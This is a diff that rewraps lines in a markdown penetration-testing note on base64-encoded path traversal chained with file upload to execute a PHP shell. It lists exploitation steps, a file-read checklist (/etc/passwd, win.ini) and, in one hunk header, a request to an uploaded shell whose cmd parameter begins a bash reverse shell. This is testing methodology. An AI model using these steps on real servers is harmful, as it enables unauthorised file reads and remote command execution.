@@ -5,7 +5,10 @@
 
 ## Overview
 
-Apps accepting file paths as base64-encoded params: encoding misleads devs/WAFs to overlook traversal — base64 is encoding, not encryption. Combined with unrestricted file upload → shell uploaded to non-web-accessible dir, traversal endpoint reaches and executes it.
+Apps accepting file paths as base64-encoded params: encoding misleads devs/WAFs
+to overlook traversal — base64 is encoding, not encryption. Combined with
+unrestricted file upload → shell uploaded to non-web-accessible dir, traversal
+endpoint reaches and executes it.
 
 ## Indicators of Vulnerability
 
@@ -18,9 +21,11 @@ Apps accepting file paths as base64-encoded params: encoding misleads devs/WAFs 
 ## Exploitation Methodology
 
 1. Intercept requests, decode base64-like params to confirm file path.
-2. Encode known-sensitive path in base64, substitute → confirm arbitrary file read.
+2. Encode known-sensitive path in base64, substitute → confirm arbitrary file
+   read.
 3. Upload PHP shell via upload endpoint. Record disclosed upload path.
-4. Encode full server-side shell path in base64, pass as traversal param → if endpoint uses `include`/`require`, shell runs.
+4. Encode full server-side shell path in base64, pass as traversal param → if
+   endpoint uses `include`/`require`, shell runs.
 
 ## Example Requests
 
@@ -88,7 +93,8 @@ GET /page?frameManagerPath=L3d3d3Jvb3QvdXBsb2Fkcy9zaGVsbC5waHA=&cmd=bash+-i+>%26
 - [ ] Try `/etc/passwd` (Linux) or `C:\Windows\win.ini` (Windows)
 - [ ] If upload exists: upload shell, reach via traversal
 - [ ] Test if traversal endpoint executes (script include) or serves as-is
-- [ ] Check upload restrictions: filename blocked but full path via traversal bypasses
+- [ ] Check upload restrictions: filename blocked but full path via traversal
+  bypasses
 
 ## Key Takeaways
 
